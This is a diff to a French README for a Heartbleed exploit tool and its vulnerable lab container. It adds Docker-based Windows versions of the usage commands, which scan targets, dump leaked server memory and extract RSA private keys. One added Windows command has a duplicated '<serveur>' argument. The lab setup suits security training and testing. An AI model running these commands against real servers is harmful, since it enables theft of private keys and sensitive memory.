@@ -39,6 +39,11 @@ docker images
 ./run.sh
 ```
 
+#### pour windows : 
+
+```bash
+docker run -it --rm -p 0.0.0.0:4433:4433 --memory=512m --memory-swap=512m --name heartbleed-box heartbleed-box:latest
+```
 
 ### Vérifier que le conteneur tourne et consulter les logs
 
@@ -69,6 +74,11 @@ docker rm heartbleed-box
 
 ```bash
 ./hb <serveur> [options]
+```
+
+#### pour windows :
+```bash
+docker run --rm -it -v "${PWD}:/app" -w /app ubuntu:22.04 ./hb <serveur> [options]
 ```
 
 
@@ -104,6 +114,11 @@ Le port mappé est `4433` :
 ./hb ip_du_serveur -p 4433 -v
 ```
 
+#### pour windows :
+```bash
+docker run --rm -it -v "${PWD}:/app" -w /app ubuntu:22.04 ./hb <serveur> ip_du_serveur -p 4433 -v
+```
+
 
 ### Scan avec plusieurs connexions et ajustement de la longueur mémoire
 
@@ -111,7 +126,10 @@ Le port mappé est `4433` :
 ```bash
 ./hb ip_du_serveur -p 4433 -l 0x4000 -n 20 -v
 ```
-
+#### pour windows :
+```bash
+docker run --rm -it -v "${PWD}:/app" -w /app ubuntu:22.04 ./hb ip_du_serveur -p 4433 -l 0x4000 -n 20 -v
+```
 
 ### Scan d’une liste de cibles depuis un fichier
 
@@ -131,6 +149,11 @@ Puis lancez :
 ./hb -f targets.txt -n 10 -v
 ```
 
+#### pour windows :
+```bash
+docker run --rm -it -v "${PWD}:/app" -w /app ubuntu:22.04 ./hb -f targets.txt -n 10 -v
+```
+
 
 ### Test sur un service nécessitant STARTTLS
 
@@ -142,6 +165,11 @@ Exemple avec SMTP :
 ./hb mail.exemple.local -p 25 -s -v
 ```
 
+#### pour windows :
+```bash
+docker run --rm -it -v "${PWD}:/app" -w /app ubuntu:22.04 ./hb mail.exemple.local -p 25 -s -v
+```
+
 
 ### Sauvegarde des données brutes, ASCII et hexdump
 
@@ -150,12 +178,22 @@ Exemple avec SMTP :
 ./hb ip_du_serveur -p 4433 -n 50 -x -r dump_brut.bin -a dump_ascii.txt
 ```
 
+#### pour windows :
+```bash
+docker run --rm -it -v "${PWD}:/app" -w /app ubuntu:22.04 ./hb ip_du_serveur -p 4433 -n 50 -x -r dump_brut.bin -a dump_ascii.txt
+```
+
 
 ### Extraction de clé privée RSA sans encombrer le terminal
 
 
 ```bash
 ./hb ip_du_serveur -p 4433 -n 200 -d -e -r mem_capture.bin
+```
+
+#### pour windows :
+```bash
+docker run --rm -it -v "${PWD}:/app" -w /app ubuntu:22.04 ./hb ip_du_serveur -p 4433 -n 200 -d -e -r mem_capture.bin
 ```
 
 
